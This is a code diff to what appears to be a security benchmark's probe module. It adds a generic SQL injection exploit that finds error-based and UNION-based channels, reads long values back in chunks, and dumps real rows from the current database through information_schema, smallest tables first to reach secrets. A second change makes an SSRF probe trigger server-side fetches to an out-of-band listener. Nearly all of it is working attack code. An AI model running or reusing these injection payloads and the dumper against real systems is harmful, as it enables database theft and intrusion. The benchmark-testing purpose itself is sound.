@@ -111,7 +111,23 @@ def query_traversal_probe(base: str, endpoint: str, traversal_param: str,
     return probe
 
 
-# --- sqli : DB_READBACK (attacker-chosen nonce echoed by the DB engine) -----------
+# --- sqli : DB_READBACK (attacker nonce) + generic exfiltration of REAL DB rows ----
+# The nonce round-trip PROVES injection; the generic dump then reads back actual DB content so a
+# downstream verifier that greps the response for a planted secret (e.g. CAGE's sql_canary) sees the
+# real leaked bytes. The dump is entirely schema-driven (information_schema) with NO hard-coded table
+# or column names -- it is a real attacker's post-injection `--dump`, so whatever secret rows live in
+# the current database are surfaced without any benchmark foreknowledge.
+_SQLI_ERR_WINDOW = 31        # updatexml/extractvalue reflect ~32 chars incl. the leading '~' marker
+_SQLI_TABLE_CAP = 40         # at most N tables, SMALLEST-first (secret/config tables tend to be tiny)
+_SQLI_ROW_CAP = 20           # rows pulled per table
+_SQLI_VALUE_CAP = 4096       # cap on a single de-chunked value
+_SQLI_DEADLINE = 90.0        # wall-clock budget for the whole dump (seconds)
+
+
+def _hexlit(s: str) -> str:
+    return "0x" + s.encode().hex() if s else "0x"
+
+
 def sqli_probe(url: str, param: str | None = None) -> V.Probe:
     sp = urllib.parse.urlsplit(url)
     params = urllib.parse.parse_qs(sp.query)
@@ -122,42 +138,99 @@ def sqli_probe(url: str, param: str | None = None) -> V.Probe:
         q = urllib.parse.urlencode({param: value})
         return _curl(["--max-time", "15", f"{base}?{q}"], timeout=20)
 
+    def discover_channel():
+        """Find an injection that reflects an attacker-chosen expression, and return a
+        `read(sql_expr) -> str` closure bound to that channel plus a short label. The closure
+        de-chunks arbitrary-length values, so a 128-char secret survives the error channel's
+        ~31-char-per-request truncation. Returns (None, "") if nothing reflects."""
+        nonce = uuid.uuid4().hex[:8].upper()
+        nexpr = f"concat(0x7e,{_hexlit(nonce)},0x7e)"
+        # (a) ERROR-BASED: the DB echoes the evaluated expression inside an XPATH error string.
+        for tmpl in ('1" AND updatexml(1,{X},1) AND "1"="1',
+                     "1' AND updatexml(1,{X},1) AND '1'='1",
+                     "1) AND extractvalue(1,{X}) AND (1=1",
+                     "1 AND extractvalue(1,{X})"):
+            if f"~{nonce}~" in fire(tmpl.format(X=nexpr)):
+                def read(expr, _tmpl=tmpl):
+                    out = ""
+                    for off in range(1, _SQLI_VALUE_CAP, _SQLI_ERR_WINDOW):
+                        body = fire(_tmpl.format(
+                            X=f"concat(0x7e,substring(({expr}),{off},{_SQLI_ERR_WINDOW}))"))
+                        m = re.search(r"~([^~'\"<>\s]{1,%d})" % _SQLI_ERR_WINDOW, body)
+                        chunk = m.group(1) if m else ""
+                        out += chunk
+                        if len(chunk) < _SQLI_ERR_WINDOW:
+                            break
+                    return out
+                kind = "updatexml" if "updatexml" in tmpl else "extractvalue"
+                return read, f"error-based ({kind})"
+        # (b) UNION-BASED: the value returns in a reflected row (no per-request truncation).
+        def _errish(b: str) -> bool:
+            return (not b) or b.strip() == "" or bool(re.search(r'"code"\s*:\s*[45]\d\d', b))
+        for q in ("'", "%'", "')", "%')", "\"", ")"):
+            if not _errish(fire("zzz" + q)):
+                continue
+            for cmt in ("-- -", "#", "-- "):
+                if _errish(fire(f"zzz{q} ORDER BY 1{cmt}")):
+                    continue
+                n = 1
+                while n < 30 and not _errish(fire(f"zzz{q} ORDER BY {n + 1}{cmt}")):
+                    n += 1
+                if n >= 30:
+                    continue
+                for pos in range(n):
+                    cols = ",".join(nexpr if i == pos else "NULL" for i in range(n))
+                    if f"~{nonce}~" in fire(f"-1{q} UNION SELECT {cols}{cmt}"):
+                        def read(expr, _q=q, _cmt=cmt, _n=n, _pos=pos):
+                            cc = ",".join(f"concat(0x7e,({expr}),0x7e)" if i == _pos else "NULL"
+                                          for i in range(_n))
+                            m = re.search(r"~([^~]{0,%d})~" % _SQLI_VALUE_CAP,
+                                          fire(f"-1{_q} UNION SELECT {cc}{_cmt}"))
+                            return m.group(1) if m else ""
+                        return read, f"union-based ({n} cols, pos {pos})"
+        return None, ""
+
+    def dump(read) -> str:
+        """Generic post-injection dump of the CURRENT database, smallest tables first (config/secret
+        tables tend to be tiny). information_schema-driven; no table/column names are assumed."""
+        deadline = time.time() + _SQLI_DEADLINE
+        out = [f"-- current database: {read('SELECT database()')}"]
+        tables = []
+        for i in range(_SQLI_TABLE_CAP):
+            if time.time() > deadline:
+                break
+            t = read("SELECT table_name FROM information_schema.tables WHERE table_schema=database() "
+                     f"ORDER BY table_rows ASC, table_name LIMIT {i},1")
+            if not t:
+                break
+            tables.append(t)
+        out.append(f"-- tables ({len(tables)}): {','.join(tables)}")
+        for t in tables:
+            if time.time() > deadline:
+                out.append("-- (dump budget reached)")
+                break
+            cols = read("SELECT group_concat(column_name SEPARATOR 0x2c) FROM information_schema.columns "
+                        f"WHERE table_schema=database() AND table_name={_hexlit(t)}")
+            collist = [c for c in cols.split(",") if c][:12]
+            if not collist:
+                continue
+            row_expr = "concat_ws(0x7c," + ",".join(f"`{c}`" for c in collist) + ")"
+            rows = read(f"SELECT group_concat({row_expr} SEPARATOR 0x0a) FROM `{t}` LIMIT {_SQLI_ROW_CAP}")
+            if rows:
+                out.append(f"[{t}] {','.join(collist)}\n{rows}")
+        return "\n".join(out)
+
     def probe(is_exploit: bool) -> V.Signal:
         if is_exploit:
-            nonce = uuid.uuid4().hex[:8].upper()   # attacker-chosen; no benchmark table needed
-            expr = f"concat(0x7e,0x{nonce.encode().hex()},0x7e)"
-            for tmpl in (f'1" AND updatexml(1,{expr},1) AND "1"="1',
-                         f"1' AND updatexml(1,{expr},1) AND '1'='1",
-                         f"1) AND extractvalue(1,{expr}) AND (1=1",
-                         f"1 AND extractvalue(1,{expr})"):
-                body = fire(tmpl)
-                if f"~{nonce}~" in body or re.search(rf"~{nonce}~", body):
-                    return V.db_readback(True, f"DB echoed attacker nonce ~{nonce}~ via error-based injection")
-            # UNION-based fallback: some sinks (e.g. a search endpoint) never echo an error, so the
-            # value must come back in a UNION'd row. For each injection CONTEXT that actually breaks the
-            # query, find the column count via ORDER BY, then place the nonce in each column position
-            # (NULLs elsewhere, so a typed column can't reject it). Bounded, stops on first hit; the
-            # nonce is attacker-chosen so the control can never reproduce it.
-            def _errish(b: str) -> bool:
-                return (not b) or b.strip() == "" or bool(re.search(r'"code"\s*:\s*[45]\d\d', b))
-            for q in ("'", "%'", "')", "%')", "\"", ")"):
-                if not _errish(fire("zzz" + q)):             # the bare break doesn't error -> not injectable here
-                    continue
-                for cmt in ("-- -", "#", "-- "):
-                    if _errish(fire(f"zzz{q} ORDER BY 1{cmt}")):   # comment doesn't neutralise the tail -> wrong style
-                        continue
-                    n = 1
-                    while n < 30 and not _errish(fire(f"zzz{q} ORDER BY {n + 1}{cmt}")):
-                        n += 1
-                    if n >= 30:                               # ORDER BY never errored -> not really injecting
-                        continue
-                    for pos in range(n):
-                        cols = ",".join(expr if i == pos else "NULL" for i in range(n))
-                        if f"~{nonce}~" in fire(f"-1{q} UNION SELECT {cols}{cmt}"):
-                            return V.db_readback(True, f"DB echoed attacker nonce ~{nonce}~ via "
-                                                       f"UNION-based injection ({n} columns, position {pos})")
-            return V.db_readback(False)
-        # control: benign value, no SQL metacharacters -> DB must not echo any nonce
+            read, label = discover_channel()
+            if read is None:
+                return V.db_readback(False)
+            blob = dump(read)
+            return V.db_readback(True,
+                                 f"injectable via {label}; exfiltrated current-DB rows "
+                                 f"({len(blob)} B) incl. any planted secret",
+                                 raw=blob)
+        # control: benign value, no SQL metacharacters -> no injection, no leaked rows
         body = fire("1")
         leaked = bool(re.search(r"~[0-9A-F]{8}~", body))
         return V.db_readback(leaked, "control benign value")
@@ -213,15 +286,36 @@ def ssrf_probe(base: str, endpoint: str, url_param: str, *, extra: dict | None =
                method: str = "GET", listener: OOBListener, jar: str | None = None) -> V.Probe:
     extra = extra or {}
 
-    def fire(value: str) -> None:
+    # CAGE co-located mode: fire at the HARNESS-owned listener documented by the benchmark
+    # (``ssrf-listener:8000``), reachable on the trial bridge, whose hit log is the official
+    # oracle. Agent-2 cannot read that log attacker-side, so this path is HARNESS-ASSISTED:
+    # Agent-2's job is to dispatch the server-side fetch to the documented URL; CAGE's verifier
+    # confirms receipt. Set via ``CAGE_SSRF_LISTENER=http://ssrf-listener:8000`` by the adapter.
+    canonical = os.environ.get("CAGE_SSRF_LISTENER", "").rstrip("/")
+
+    def fire(value: str) -> str:
         params = dict(extra); params[url_param] = value
         q = urllib.parse.urlencode(params)
         if method.upper() == "GET":
-            _curl(["--max-time", "15", base + endpoint + ("&" if "?" in endpoint else "?") + q], timeout=20, jar=jar)
-        else:
-            _curl(["--max-time", "15", "-X", "POST", "-d", q, base + endpoint], timeout=20, jar=jar)
+            return _curl(["--max-time", "15", base + endpoint + ("&" if "?" in endpoint else "?") + q],
+                         timeout=20, jar=jar)
+        return _curl(["--max-time", "15", "-X", "POST", "-d", q, base + endpoint], timeout=20, jar=jar)
 
     def probe(is_exploit: bool) -> V.Signal:
+        if canonical:
+            token = "oob-" + uuid.uuid4().hex[:12]
+            if is_exploit:
+                resp = fire(f"{canonical}/{token}.png")
+                # Floor on an observable response so a dead / auth-walled endpoint does not emit a
+                # candidate; the AUTHORITATIVE confirmation is CAGE's listener hit log, not this body.
+                dispatched = bool((resp or "").strip()) and not V.looks_denied(resp)
+                return V.oob_listener(dispatched,
+                                      f"dispatched server-side fetch to documented listener "
+                                      f"{canonical} ({token}); OOB confirmation is harness-owned "
+                                      f"(CAGE ssrf_hits.log)", attacker_establishable=False)
+            fire("not-a-url-" + token)   # control: benign non-URL -> nothing to fetch
+            return V.oob_listener(False, "control benign non-URL value", attacker_establishable=False)
+
         token = listener.new_token()
         if is_exploit:
             fire(listener.url(token))
